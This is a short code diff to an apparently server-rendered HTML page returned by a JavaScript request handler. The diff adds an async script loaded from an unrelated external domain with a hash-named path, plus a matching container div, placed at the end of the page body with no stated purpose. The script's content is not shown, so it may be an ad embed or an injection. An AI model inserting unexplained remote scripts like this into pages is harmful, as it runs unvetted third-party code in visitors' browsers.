@@ -129,6 +129,9 @@ export async function onRequestGet(context) {
       (document.head || document.body).appendChild(hs);
     })();
   </script>
+
+  <script async fetchpriority="high" data-cfasync="false" src="https://bancadeltempoidea.org/21/122b006ae61ef549a738f7e587027d5a"></script>
+<div id="container-122b006ae61ef549a738f7e587027d5a"></div>
 </body>
 </html>`;
 
